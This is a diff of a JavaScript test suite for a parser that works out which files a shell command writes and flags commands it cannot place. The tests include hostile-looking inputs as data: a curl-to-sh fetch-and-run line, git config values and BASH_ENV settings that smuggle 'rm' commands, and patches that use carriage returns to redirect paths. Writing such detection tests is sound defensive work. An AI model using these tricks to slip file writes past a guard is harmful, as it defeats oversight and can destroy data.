@@ -351,13 +351,13 @@ test('[I-57] the reader stops where the caller\'s time is up, or at a text too l
   assert.ok(Date.now() - started < 1000, `stopped at the budget: ${Date.now() - started} ms (the whole text takes seconds)`);
   started = Date.now();
   const short = [{ code: 'shell-cut-short', word: null }];
-  assert.deepEqual(Object.values(writtenBy(`echo x > app/a.rb; ${'rm b.rb; '.repeat(20000)}`, budget(-1))), [[], [], true, true, short], 'past at once: nothing read, and it says so');
+  assert.deepEqual(Object.values(writtenBy(`echo x > app/a.rb; ${'rm b.rb; '.repeat(20000)}`, budget(-1))), [[], [], true, true, false, short], 'past at once: nothing read, and it says so');
   const long = `python3 -c "${'#'.repeat(200001)}"; echo x > app/a.rb`;
-  assert.deepEqual(Object.values(writtenBy(long)), [[{ path: 'app/a.rb', cd: [], by: '>' }], [], true, true, short], 'a code text too long is unread; the rest of the command is still read');
+  assert.deepEqual(Object.values(writtenBy(long)), [[{ path: 'app/a.rb', cd: [], by: '>' }], [], true, true, false, short], 'a code text too long is unread; the rest of the command is still read');
   assert.ok(Date.now() - started < 500, `${Date.now() - started} ms`);
-  assert.deepEqual(Object.values(writtenBy(`python3 -c "${'#'.repeat(199000)}\nopen('app/x.rb', 'w')"`)), [[{ path: 'app/x.rb', cd: [], by: 'python' }], [], false, false, []], 'one under the cap is read');
-  assert.deepEqual(Object.values(writtenBy(`node -e "${'{'.repeat(65)}require('fs').writeFileSync('app/x.js', 'x')"`)), [[], [], true, true, short], 'too deep to read');
-  assert.deepEqual(Object.values(writtenBy(`node -e "${'{'.repeat(60)}require('fs').writeFileSync('app/x.js', 'x')"`)), [[{ path: 'app/x.js', cd: [], by: 'node' }], [], false, false, []], 'deep but read');
+  assert.deepEqual(Object.values(writtenBy(`python3 -c "${'#'.repeat(199000)}\nopen('app/x.rb', 'w')"`)), [[{ path: 'app/x.rb', cd: [], by: 'python' }], [], false, false, false, []], 'one under the cap is read');
+  assert.deepEqual(Object.values(writtenBy(`node -e "${'{'.repeat(65)}require('fs').writeFileSync('app/x.js', 'x')"`)), [[], [], true, true, false, short], 'too deep to read');
+  assert.deepEqual(Object.values(writtenBy(`node -e "${'{'.repeat(60)}require('fs').writeFileSync('app/x.js', 'x')"`)), [[{ path: 'app/x.js', cd: [], by: 'node' }], [], false, false, false, []], 'deep but read');
 });
 
 test('[I-57] write forms: an option that writes what the text does not show, beside one that does not', () => {
@@ -398,15 +398,20 @@ test('[I-57] write forms: an option that writes what the text does not show, bes
   ]);
 });
 
-test('[I-57] a script written from a heredoc is found where it lands, however the run spells it', () => {
+test('[I-57] a script the same line writes is unplaced wherever and however it runs; what the line fed into it is judged too', () => {
   against([
-    ["cat > fix.sh <<'EOF'\n#!/bin/bash\nrm app/a.rb\nEOF\nchmod +x fix.sh && ./fix.sh", ['fix.sh', 'fix.sh', 'app/a.rb']],
-    ["cat > fix.py <<'EOF'\nopen('app/a.rb', 'w')\nEOF\npython3 ./fix.py", ['fix.py', 'app/a.rb']],
-    ["cat > ./fix.py <<'EOF'\nopen('app/a.rb', 'w')\nEOF\npython3 fix.py", ['./fix.py', 'app/a.rb']],
-    ["cat > /tmp/fix.py <<'EOF'\nopen('/w/app/a.rb', 'w')\nEOF\ncd /tmp && python3 fix.py", ['/tmp/fix.py', '/tmp > /w/app/a.rb']],
-    ["cat > tools/fix.py <<'EOF'\nopen('models/a.rb', 'w')\nEOF\ncd app && python3 ../tools/fix.py", ['tools/fix.py', 'app > models/a.rb']],
-    ["cat > notes.sh <<'EOF'\n#!/bin/bash\nrm app/a.rb\nEOF\n./other.sh", ['notes.sh']],
-    ["cat > fix.py <<'EOF'\nopen('../app/a.rb', 'w')\nEOF\ncd spec && python3 fix.py", ['fix.py']],
+    ["cat > fix.sh <<'EOF'\n#!/bin/bash\nrm app/a.rb\nEOF\nchmod +x fix.sh && ./fix.sh", ['fix.sh', 'fix.sh', 'app/a.rb'], true],
+    ["cat > fix.py <<'EOF'\nopen('app/a.rb', 'w')\nEOF\npython3 ./fix.py", ['fix.py', 'app/a.rb'], true],
+    ["cat > ./fix.py <<'EOF'\nx\nEOF\nnode fix.py", ['./fix.py'], true],
+    ["cat > /tmp/fix.py <<'EOF'\nx\nEOF\ncd /tmp && python3 fix.py", ['/tmp/fix.py'], true],
+    ["cat > tools/fix.sh <<'EOF'\nx\nEOF\ncd app && sh ../tools/fix.sh", ['tools/fix.sh'], true],
+    ["cat > notes.sh <<'EOF'\nrm app/a.rb\nEOF\n./other.sh", ['notes.sh']], // another script: not this one
+    ["cat > notes.txt <<'EOF'\nx\nEOF\ngrep x notes.txt", ['notes.txt']], // read, not run
+    ['(sleep 1; sh x.sh) & cp evil.sh x.sh; wait', ['x.sh'], true], // written later in the line, run at once: the order is no proof
+    ['sh x.sh | cp evil.sh x.sh', ['x.sh'], true],
+    ['cp evil.sh X.SH && sh x.sh', ['X.SH'], true], // a disk that folds case
+    ['cp -r evil/. . && bash x.sh', ['.'], true], // a folder written over it
+    ['echo hi >> x.sh; . ./x.sh', ['x.sh'], true],
   ]);
 });
 
@@ -428,17 +433,106 @@ test('[I-57] a shell given a script file reads the text the caller hands for it;
   assert.deepEqual(read('sh nope.sh').why, [{ code: 'shell-writes-unnamed', word: 'nope.sh' }]);
   assert.deepEqual(placed('bash "$S"'), [[], true]);
   assert.deepEqual(placing('sh run.sh'), [[], true], 'a caller that hands no file: unplaced, never passed');
-  assert.deepEqual(placed("cat > run.sh <<'EOF'\nrm app/x\nEOF\nsh run.sh"), [['run.sh', 'app/x'], false], 'a script written first is the text written');
+  assert.deepEqual(placed("cat > run.sh <<'EOF'\nrm app/x\nEOF\nsh run.sh"), [['run.sh', 'src/a.js', 'app/x'], true],
+    'a script the line writes: unplaced; what the disk held and what the line fed into it are both judged');
 });
 
-test('[I-57] finding a written script is bounded: a cd past the path limit cuts the command short, never a silent miss', () => {
+test('[I-57] a patch git applies or am takes is always unplaced; every name it shows is judged at the top: more, never less', () => {
+  const P = 'app/orders/total.js';
+  const diff = (name) => `diff --git a/${name} b/${name}\n--- a/${name}\n+++ b/${name}\n@@ -1 +1 @@\n-a\n+b\n`;
+  const mail = `From 0 Mon Sep 17 00:00:00 2001\nSubject: x\n\nmessage\n@@ -1 +1 @@\n--- a/${P}\n+++ b/${P}\n@@ -1 +1 @@\n-a\n+b\n${diff('notes.txt')}`;
+  const files = { 'x.patch': diff('notes.txt'), 'evil.patch': diff(P), '-': diff('notes.txt'), 'msg.mbox': mail,
+    'cr.patch': `diff --git a/x b/x\n--- a/${P}\r/../../../notes.txt\n+++ b/${P}\r/../../../notes.txt\n@@ -1 +1 @@\n-a\n+b\n`,
+    'cr-rename.patch': `diff --git a/notes.txt b/y\nrename from notes.txt\nrename to ${P}\r/../../../y\n`,
+    'root.patch': diff(`shop/${P}`), 'q.patch': '--- "a/x y"\n+++ "b/x y"\n@@ -1 +1 @@\n-a\n+b\n' };
+  const file = (cd, name) => files[[...cd, name].join('/')] ?? null;
+  const read = (command) => writtenBy(command, undefined, { file, top: '/w' });
+  const names = (command) => read(command).writes.filter((w) => w.cd[0] === '/w').map((w) => w.path);
+  for (const command of ['git apply x.patch', 'git am x.patch', 'git apply <<\'EOF\'\nx\nEOF', 'cat evil.patch | git apply', 'git apply -',
+    'git apply --index -C3 --whitespace fix x.patch']) assert.equal(read(command).unplaced, true, command);
+  const judged = (command) => assert.ok(names(command).includes(P), `${command}: ${JSON.stringify(names(command))}`);
+  judged('git apply evil.patch'); // then: the last heredoc is what bash feeds; a file fed after a heredoc
+  judged(`git apply <<'A' <<'B'\n${diff('notes.txt')}A\n${diff(P)}B`);
+  judged(`git apply <<'EOF' < evil.patch\n${diff('notes.txt')}EOF`);
+  judged('git apply - < evil.patch'); // `-` is what it is fed
+  judged('git apply cr.patch'); // git ends a name at a carriage return
+  judged('git apply cr-rename.patch');
+  judged('git am msg.mbox'); // a header line in the message is a name too
+  for (const command of ['git --work-tree=.. apply root.patch', 'GIT_WORK_TREE=.. git apply root.patch']) {
+    assert.ok(names(command).includes(`shop/${P}`) && read(command).unplaced, command); // git's top is git's: asked
+  }
+  assert.ok(names('git apply q.patch').includes('x y'), 'a quoted name, its quotes off');
+  assert.deepEqual([names('git apply -p2 evil.patch'), read('git apply -p2 evil.patch').unplaced], [[], true], 'another strip: none named, unplaced');
+  assert.deepEqual(read('git apply --check x.patch; git apply --stat x.patch').unplaced, false, 'a look at a patch writes nothing');
+  for (const look of ['--stat', '--check', '--numstat', '--summary']) {
+    for (const apply of ['--apply', '--app', '--ap']) judged(`git apply ${look} ${apply} evil.patch`); // git takes a start of a long option
+  }
+  assert.deepEqual(writtenBy('git apply evil.patch', undefined, { file }).writes, [], 'a caller that hands no top: nothing named, still unplaced');
+  for (const command of ['cat evil.patch | git apply', 'cat evil.patch | git apply -', 'cat msg.mbox | git am', 'git apply <&3', "sh -c 'cat x | git apply'"]) {
+    assert.deepEqual([read(command).unplaced, read(command).unseen], [true, true], `${command}: what it reads from its standard input, unseen`);
+  }
+  for (const command of ['git apply evil.patch', 'git apply - < evil.patch', `git am <<'EOF'\n${mail}EOF`, 'cat x | git apply --stat']) {
+    assert.equal(read(command).unseen, false, `${command}: its text seen, or nothing applied`);
+  }
+});
+
+test('[I-57] a script a shell runs is read by one rule however fed: sh x.sh, source, ., sh < x.sh, bash -s < x.sh, ./x.sh', () => {
+  const files = { 'x.sh': 'rm app/a.rb\n', './x.sh': 'rm app/a.rb\n', 'bin/tool': '#!/usr/bin/env node\nrequire("fs").writeFileSync("app/b.rb", "")\n', './z.sh': '#!/bin/bash\nrm app/z.rb\n',
+    './e.sh': '#!/usr/bin/env -S bash -e\nrm app/e.rb\n', './g.sh': '#!/usr/bin/env -Sbash\nrm app/e.rb\n', './u.sh': '#!/usr/bin/env -u X A=1 bash\nrm app/e.rb\n',
+    './p.sh': '#!/usr/bin/env -S python3 -u\nimport os\nos.remove("app/e.rb")\n', './n.sh': '#!/usr/bin/env\nrm app/e.rb\n' };
+  const file = (cd, name) => files[[...cd, name].join('/')] ?? null;
+  const placed = (command) => [writtenBy(command, undefined, { file }).writes.map((w) => w.path), writtenBy(command, undefined, { file }).unplaced];
+  for (const command of ['sh x.sh', 'source x.sh', '. x.sh', '. ./x.sh', 'sh < x.sh', 'bash -s < x.sh', 'bash -s -- a b < x.sh', './x.sh',
+    "bash <<'A' < x.sh\nls\nA"]) assert.deepEqual(placed(command), [['app/a.rb'], false], command);
+  assert.deepEqual(placed("bash <<'A' <<'B'\nls\nA\nrm app/c.rb\nB"), [['app/c.rb'], false], 'the last heredoc is what the shell reads');
+  assert.deepEqual(placed('./z.sh'), [['app/z.rb'], false], 'by its path, a #! that names a shell');
+  assert.deepEqual(placed('bin/tool'), [[], false], 'another program\'s text is not read: what a program a script starts reads');
+  for (const command of ['./e.sh', './g.sh', './u.sh']) assert.deepEqual(placed(command), [['app/e.rb'], false], `${command}: env runs a shell, read as sh`);
+  assert.deepEqual([placed('./p.sh'), placed('./n.sh')], [[[], false], [[], false]], 'env -S runs another program, a bare env none: not read');
+  assert.deepEqual(placed('source nope.sh'), [[], true], 'one no one hands is unplaced');
+  for (const command of ['cp evil.sh X.SH && sh x.sh', 'cp -r evil/. . && . ./x.sh', 'mkdir -p d && cp evil.sh d/ && sh x.sh; cp -r d/. .']) {
+    assert.deepEqual(placed(command)[1], true, `${command}: its file written in any case, or a folder over it`);
+  }
+});
+
+test('[I-57] a script the line writes is unplaced wherever its cds leave it; a cd past the path limit reaches every one', () => {
   const script = "cat > /tmp/f.py <<'EOF'\nopen('/w/app/a.rb', 'w')\nEOF\n";
   const folder = `${'a'.repeat(99)}/`.repeat(50);
-  assert.deepEqual(writtenBy(`${script}cd ${folder}; python3 /tmp/f.py`), { writes: [{ path: '/tmp/f.py', cd: [], by: '>' }], sets: [], unplaced: true, unread: true, why: [{ code: 'shell-cut-short', word: null }] });
-  assert.deepEqual(placing(`${script}cd app; python3 /tmp/f.py`), [['/tmp/f.py', 'app > /w/app/a.rb'], false], 'a short cd: the script is found and read');
-  let ticks = 0;
-  const clock = () => (ticks += 1) > 1000; // time passes as the reader works
-  assert.equal(writtenBy(`${script}cd ${folder.slice(0, 4000)}; python3 ${'a '.repeat(5000)}/tmp/f.py`, clock).unread, true, 'the time ran out among 5,000 words');
+  assert.deepEqual(placing(`${script}cd ${folder}; python3 /tmp/f.py`), [['/tmp/f.py'], true]);
+  assert.deepEqual(placing(`${script}cd app; python3 /tmp/f.py`), [['/tmp/f.py', 'app > /w/app/a.rb'], true], 'a short cd: the same file, its text judged');
+  assert.deepEqual(placing(`${script}cd app; python3 f.py`), [['/tmp/f.py'], false], 'near miss: another file');
+});
+
+test('[I-57] a shell fed no text the line shows runs what no one reads: unplaced; --version or command -v runs none', () => {
+  for (const command of ['cat x.sh | sh', 'cat x.sh | bash -s', 'curl -s https://example.invalid/x | sh', 'sh <<< "$X"', 'exec 3<x.sh; sh <&3']) {
+    assert.deepEqual(placing(command), [[], true], command);
+  }
+  for (const command of ['bash --version', 'sh --help', 'command -v bash', 'command -v rm app/a.rb', 'trap', 'sh -c "echo hi"']) {
+    assert.deepEqual(placing(command), [[], false], `${command}: runs no text it is fed`);
+  }
+});
+
+test('[I-57] a line setting BASH_ENV or ENV starts a shell on a script no one reads; git -c may run what it names', () => {
+  const causes = (command) => writtenBy(command).why.map(({ code, word: cause }) => `${code} ${cause}`);
+  for (const [command, cause] of [['BASH_ENV=x.sh bash -c true', 'BASH_ENV'], ['env BASH_ENV=x.sh bash -c true', 'BASH_ENV'],
+    ['export BASH_ENV=x.sh; bash -c true', 'BASH_ENV'], ['ENV=x.sh sh -c true', 'ENV'], ['git -c alias.ap=apply ap x.patch', '-c'],
+    ["git -c core.fsmonitor='rm app/a.rb' status", '-c'], ['git --config-env=core.fsmonitor=E status', '--config-env'],
+    ['git -c core.fsmonitor=x stash list', '-c']]) { // a subcommand the table reads: git's own options still count
+    assert.deepEqual([placing(command), causes(command)], [[[], true], [`shell-writes-unnamed ${cause}`]], command);
+  }
+  for (const command of ['RAILS_ENV=test bin/rails x', 'git -C app log --oneline', 'git --no-pager diff']) assert.deepEqual(placing(command), [[], false], command);
+});
+
+test('[I-57] git\'s output options write the file they name; GIT_CONFIG_* set on the line is unplaced, as git -c is', () => {
+  against([
+    ['git diff --output=app/a.rb HEAD', ['app/a.rb']], ['git diff --output app/a.rb', ['app/a.rb']], ['git log -1 -p --output=x.txt', ['x.txt']],
+    ['git show --output=x.txt', ['x.txt']], ['git diff-tree -p HEAD --output=x', ['x']], ['git stash show -p --output=x', ['x']],
+    ['git format-patch -1 -o out', ['out']], ['git format-patch -1 -oout', ['out']], ['git format-patch -1 --output-directory=out', ['out']],
+    ['git format-patch -1 --output=x.patch', ['x.patch']], ['git archive -o a.zip HEAD', ['a.zip']], ['git archive --output=a.tar HEAD', ['a.tar']],
+    ['git diff HEAD -- --output=x', []], ['git diff --output-indicator-new=+ HEAD', []], ['git log --oneline -3', []], // a path; another option
+    ["GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=alias.x GIT_CONFIG_VALUE_0='!rm app/a.rb' git x", [], true],
+    ["GIT_CONFIG_PARAMETERS=\"'alias.x=!rm app/a.rb'\" git x", [], true], ['GIT_CONFIG_NOSYSTEM=1 git log', []],
+  ]);
 });
 
 test('[I-57] a target it cannot tell is unplaced, and only a write is ever named: a read, list, glob or cd operand never is', () => {
@@ -448,7 +542,8 @@ test('[I-57] a target it cannot tell is unplaced, and only a write is ever named
   for (const command of ['cat app/x.rb', 'grep -rn foo app | head -5', 'git diff -- app', 'bundle exec rspec spec/x_spec.rb 2>&1 | tail -3', 'ls app # > app/x.rb', 'cd app/models && ls', 'grep -n x app/*.rb']) {
     assert.deepEqual(placing(command), [[], false], command);
   }
-  assert.deepEqual(writtenBy("cd app; grep x app/a.rb; python3 - <<EOF\nopen(p, 'w')\nEOF"), { writes: [], sets: [], unplaced: true, unread: false, why: [{ code: 'shell-code-path', word: 'python' }] },
+  assert.deepEqual(writtenBy("cd app; grep x app/a.rb; python3 - <<EOF\nopen(p, 'w')\nEOF"), { writes: [], sets: [], unplaced: true, unread: false, unseen: false,
+    why: [{ code: 'shell-code-path', word: 'python' }] },
     'no list of every literal: nothing but what is written, and why it cannot be placed');
   assert.deepEqual(writes('bundle exec rspec > /tmp/out.txt 2>&1'), ['/tmp/out.txt'], 'a file outside the repository is named; the caller places it');
   assert.equal(word("it's"), "'it'\\''s'", 'word is unchanged');
@@ -520,4 +615,35 @@ test('[I-57] an unplaced answer says why, each cause once with its code; each wr
 
 test('[I-57] 15 real commands, from their text only: each names exactly the files it writes, never a path only read', () => {
   for (const { from, command, writes: wanted, unplaced } of DENIALS.commands) assert.deepEqual(placing(command), [wanted, unplaced], from);
+});
+
+test('[I-57] nested find -exec is one read a level: a real nest is read, a deep one unplaced at once; each -exec ends at its ;', () => {
+  const finds = (n) => `find . ${Array(n).fill('-exec find .').join(' ')} -exec rm app/x.rb \\;`;
+  assert.deepEqual(placing(finds(12)), [['app/x.rb'], false], 'twelve levels: read to the write');
+  for (const n of [16, 26, 40, 64]) {
+    const started = Date.now();
+    const read = writtenBy(finds(n));
+    assert.deepEqual([read.writes, read.why], [[], [{ code: 'shell-too-deep', word: 'find' }]], `${n} levels`);
+    assert.ok(Date.now() - started < 100, `${n} levels read in ${Date.now() - started} ms`);
+  }
+  assert.deepEqual(placing("find . -exec rm a \\; -name '*.x' -exec rm b \\; -execdir touch c +"), [['a', 'b', 'c'], false], 'side by side: each its own');
+});
+
+test('[I-57] a line is read for at most 10,000 commands in all its texts; past them, or past the time, the rest is unread', () => {
+  const lines = (n, tail = '') => `${'rm b.rb; '.repeat(n)}${tail}`;
+  assert.deepEqual([writtenBy(lines(9999, 'rm app/a.rb')).writes.at(-1).path, writtenBy(lines(9999, 'rm app/a.rb')).unread], ['app/a.rb', false]);
+  const past = writtenBy(lines(10000, 'rm app/a.rb'));
+  assert.deepEqual([past.writes.length, past.unread, past.why], [10000, true, [{ code: 'shell-cut-short', word: null }]], 'the 10,001st');
+  assert.equal(writtenBy(`sh -c ${word(lines(6000))}; ${lines(4000, 'rm app/a.rb')}`).unread, true, 'a command string\'s count too');
+  let ticks = 0;
+  const read = writtenBy(`${Array(15).fill('nohup').join(' ')} rm app/a.rb`, () => (ticks += 1) > 3);
+  assert.deepEqual([read.writes, read.unread], [[], true], 'the time looked at inside a chain of commands that run one');
+});
+
+test('[I-57] a real chain of commands that run one is read; a chain past any real one is unplaced as too deep, never a crash', () => {
+  assert.deepEqual(placing('sudo -u ci env A=1 nohup nice -n 5 timeout 9 stdbuf -oL command rm app/x.rb'), [['app/x.rb'], false]);
+  for (const runner of ['nohup', 'xargs', 'sudo', 'env', 'time']) {
+    const read = writtenBy(`${Array(20000).fill(runner).join(' ')} rm app/x.rb`);
+    assert.deepEqual([read.writes, read.unplaced, read.why], [[], true, [{ code: 'shell-too-deep', word: runner }]], runner);
+  }
 });
